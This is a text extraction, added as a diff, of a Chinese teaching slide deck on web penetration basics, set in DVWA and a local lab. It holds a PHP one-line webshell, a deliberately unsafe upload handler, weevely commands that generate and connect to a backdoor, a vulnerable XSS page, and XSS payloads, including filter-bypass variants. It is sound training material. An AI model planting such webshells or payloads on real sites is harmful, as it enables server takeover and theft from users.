@@ -1,0 +1,194 @@
+# 14：第十一章 WEB渗透实战基础.pptx
+共 40 张幻灯片
+
+
+## 幻灯片 1
+第十一章   WEB渗透实战基础
+知识点一：文件上传漏洞
+知识点二：跨站脚本攻击
+
+## 幻灯片 2
+知识点一：文件上传漏洞
+
+## 幻灯片 3
+指网络攻击者上传了一个可执行的文件到服务器并执行。这里上传的文件可以是木马，病毒，恶意脚本或者WebShell等。这种攻击方式是最为直接和有效的，部分文件上传漏洞的利用技术门槛非常的低，对于攻击者来说很容易实施。
+这里需要特别说明的是上传漏洞的利用经常会使用WebShell，而WebShell的植入远不止文件上传这一种方式。
+
+## 幻灯片 4
+WebShell就是以asp、php、jsp或者cgi等网页文件形式存在的一种命令执行环境，也可以将其称之为一种网页后门。
+
+## 幻灯片 5
+除此之外，通过一句话木马的小马来提交功能更强大的大马可以更容易通过应用本身的检测。
+举例，编写test.php，存储到PHPNOW的Web目录下，代码如下：
+
+| <?php eval($_POST['uname']); ?> 
+<form id="form1" name="form1" method="post" action="test.php">
+	<input name="uname" type="text" id="uname" />
+	<input type="submit" name="Submit" value="提交" />
+</form> |
+|---|
+
+## 幻灯片 6
+在输入框中输入“phpinfo();”运行后：
+
+## 幻灯片 7
+大部分的网站和应用系统都有上传功能，如用户头像上传，图片上传，文档上传等。
+文件上传漏洞原理
+
+## 幻灯片 8
+
+## 幻灯片 9
+一个php文件上传代码如下：
+
+| <form action="" enctype="multipart/form-data" method="post" 
+name="uploadfile">上传文件：<input type="file" name="upfile" /><br> 
+<input type="submit" value="上传" /></form> 
+<?php  
+if( is_uploaded_file($_FILES['upfile']['tmp_name'])){ 
+$upfile=$_FILES["upfile"]; 
+//获取数组里面的值 
+$name=$upfile["name"];//上传文件的文件名 
+$type=$upfile["type"];//上传文件的类型 
+$size=$upfile["size"];//上传文件的大小 
+$tmp_name=$upfile["tmp_name"];//上传文件的临时存放路径 
+   
+$error=$upfile["error"];//上传后系统返回的值  
+//把上传的临时文件移动到up目录下面 
+move_uploaded_file($tmp_name,'up/'.$name); 
+$destination="up/".$name;  
+echo $destination;
+}  ?> |
+|---|
+
+## 幻灯片 10
+安装OWASP测试环境，在其中的DVWA里实现一句话木马的上传。并用Kail Linux中的自带的webshell工具weevely连接后门，获取服务器权限。
+
+## 幻灯片 11
+通过用户名user密码user登录，将网页左下端的DVWA Security设置为Low。然后选择Upload，如下：
+
+## 幻灯片 12
+然后，打开Kali Linux终端，输入命令weevely，可以看到基本的使用方法。效果如下：
+
+## 幻灯片 13
+按照提示的使用方法，输入命令weevely generate pass shell.php 来生成一句话木马shell.php，连接密码是pass。执行效果如下：
+相比一句话木马，所产生的webshell将具有更强大的后门能力、免杀能力
+
+## 幻灯片 14
+回到上传页面点击Browse按钮，将我们生成的文件shell.php进行上传。效果如下：
+可以看到文件上传成功，并且页面回显出我们上传文件的路径。
+
+## 幻灯片 15
+打开终端，使用命令weevely http://192.168.209.136/dvwa/hackable/uploads/shell.php pass连接后门，拿到服务器权限。这个时候就相当于ssh远程连接了服务器，可以任意命令执行了，效果如下：
+执行ls命令，可以看到当前目录下的文件，其中就有我们上传的shell.php。
+
+## 幻灯片 16
+
+## 幻灯片 17
+知识点二：跨站脚本攻击
+
+## 幻灯片 18
+XSS在OWASP 2013年度Web应用程序十大漏洞中位居第三。Web应用程序经常存在XSS漏洞。跨站脚本攻击与SQL注入攻击区别在于：XSS主要影响的是Web应用程序的用户，而SQL注入则主要影响Web应用程序自身。
+
+## 幻灯片 19
+现在大多数网站都使用JavaScript或VBScript来执行计算、页面格式化、cookie管理以及其他客户动作。这类脚本是在浏览网站的用户的计算机（客户机）上运行的，而不是在Web服务器自身中运行。
+
+## 幻灯片 20
+下面是一个简单的脚本示例：
+在这个简单的实例中，该网页通过JavaScript指示Web浏览器将该文本A script was used to display this text输出。
+<html> <head> </head> <body>
+<script type="text/javascript">
+document.write("A script was used to display this text");
+</script>
+</body> </html>
+
+## 幻灯片 21
+当浏览器执行该脚本时，最终的页面如下图所示：
+
+## 幻灯片 22
+浏览该网站的用户不会察觉到本地运行的脚本对网页的内容进行了转换。从浏览器呈现的视图来看，它看上去与静态HTML页面没有任何的区别。只有当用户查看HTML源代码时才可能看到JavaScript，如下图所示：
+
+## 幻灯片 23
+大多数浏览器都包含脚本支持，而且通常情况下是默认启用的。
+启用并使用脚本并不是XSS漏洞存在的原因。只有当Web应用程序开发人员犯错误时才会变得危险。
+下面的脚本是安全的：
+<script>
+function myFunction()
+{
+alert("Hello World!");
+}
+</script>
+
+## 幻灯片 24
+XSS根据其特征和利用手法的不同，主要分成两大类型：
+
+## 幻灯片 25
+这个php页面将传入的参数name未经过有效性检验而直接写入到响应结果中，所以这个页面容易受到XSS攻击。
+<?php
+if(!array_key_exists ("name", $_GET) || $_GET['name'] == NULL || $_GET['name'] == '')
+{
+$isempty = true;
+} else {
+echo '<pre>';
+echo 'Hello ' . $_GET['name'];
+echo '</pre>';
+}?>
+
+## 幻灯片 26
+如果攻击者输入如下脚本:<script>alert(‘xss’)</script>。如下图可以看出，传入的脚本在客户端服务器中得以执行。这个警告框证明此Web应用程序存在可被反射式XSS攻击的漏洞。
+
+## 幻灯片 27
+例如，如果论坛或博客网站允许用户上传内容而不进行适当的有效性检查或编码，那么这个网站就容易受到存储式XSS攻击。
+
+## 幻灯片 28
+在这个示例中，我们向该留言板提交攻击脚本，该脚本会存储在其后台数据库服务器，每当用户查看留言板时，则会弹出对话框：
+
+## 幻灯片 29
+上面演示的XSS攻击只是显示一个警告框，但是在现实的攻击案例中，攻击者有可能进行更具破坏性的攻击。例如。恶意脚本可以将cookie值上传到攻击者的网站，从而有可能让攻击者以该用户的身份登入或恢复正在进行中的会话。脚本还可以改写页面内容，使其看上去已经被涂鸦。
+
+## 幻灯片 30
+JavaScript还可以轻易地实施下面的任何攻击：
+通过cookie窃取实现会话劫持
+按键记录，将所有输入的文本发送到攻击者网站
+网站涂改
+向网页中注入链接或广告
+立即将网页重定向到恶意网站
+窃取用户登录凭证
+等等
+
+## 幻灯片 31
+一般来说，存储式XSS的风险会高于反射式XSS。因为存储式XSS会保存在服务器上，有可能会跨页面存在。它不改变页面URL的原有结构，因此有时候还能逃过一些IDS的检测。比如IE8的XSS Filter和Firefox的Noscript Extension，都会检查地址栏中的地址是否包含XSS脚本。而跨页面的存储式XSS可能会绕过这些检测工具。
+
+## 幻灯片 32
+从攻击过程来说，反射式XSS一般要求攻击者诱使用户点击一个包含XSS代码的URL链接；而存储式XSS则只需让用户查看一个正常的URL链接，而这个链接中存储了一段脚本。比如一个Web邮箱的邮件正文页面存在一个存储式XSS漏洞，当用户打开一封新邮件时，XSS Payload会被执行。这样的漏洞极其隐蔽，且埋伏在用户的正常业务中，风险颇高。
+
+## 幻灯片 33
+对如下示例代码的php网页进行XSS攻击，实现简单的弹窗效果即可
+
+## 幻灯片 34
+
+## 幻灯片 35
+首先从黑盒测试的角度来进行实验
+访问URL：http://192.168.19.131/xss_test.php
+页面显示效果如下：
+
+## 幻灯片 36
+如图可以看到一个Submit按钮和输入框，并且还有标题提示XSS。于是输入上面学过最简单的XSS脚本：<script>alert('xss')</script>来进行测试。点击Submit按钮以后，效果如下：
+
+## 幻灯片 37
+结果发现Hello后面出现了我们输入的内容，并且输入框中的回显过滤了script关键字，这个时候考虑后台只是最简单的一次过滤。于是可以利用双写关键字绕过，构造脚本：<scrscriptipt>alert('xss')</scscriptript>测试。执行效果如下：
+
+## 幻灯片 38
+现虽然输入框中的回显确实是我们想要攻击的脚本，但是代码并没有执行。因为在黑盒测试情况下，我们并不能看到全部代码的整个逻辑，所以无法判断问题到底出在哪里。这个时候我们可以在页面点击右键查看源码，尝试从源码片段中分析问题。右键源码如下：
+如果可以成功执行alert函数的话，页面将会跳出一个确认框，显示Congratulations~
+分析这行代码知道，虽然我们成功的插入了<script></script>标签组,但是我们并没有跳出input的标签，使得我们的脚本仅仅可以回显而不能利用。
+Htmlspecialchars函数可以有效防止XSS脚本攻击，是一个过滤函数，实现预定义字符的转换
+
+## 幻灯片 39
+这个时候的思路就是想办法将前面的<input>标签闭合，于是构造如下脚本：
+"><scrscriptipt>alert('XSS')</scscriptript><!—
+弹处确认框，XSS攻击成功。执行效果如下：
+重要提醒：如果实践过程出现错误，通常表现为输入的双引号不能正常被处理，是因为php服务器自动会对输入的双引号等进行转义，以预防用户构造特殊输入进行攻击，比如本实验所进行的攻击。为了确保实验可以成功运行，请在phpnow安装目录下搜索文件php-apache2handler.ini，并将“magic_quotes_gpc = On”设置为“magic_quotes_gpc = Off”。
+
+## 幻灯片 40
+必须是javascript脚本吗？
+请同学们继续实验并与大家分享经验……
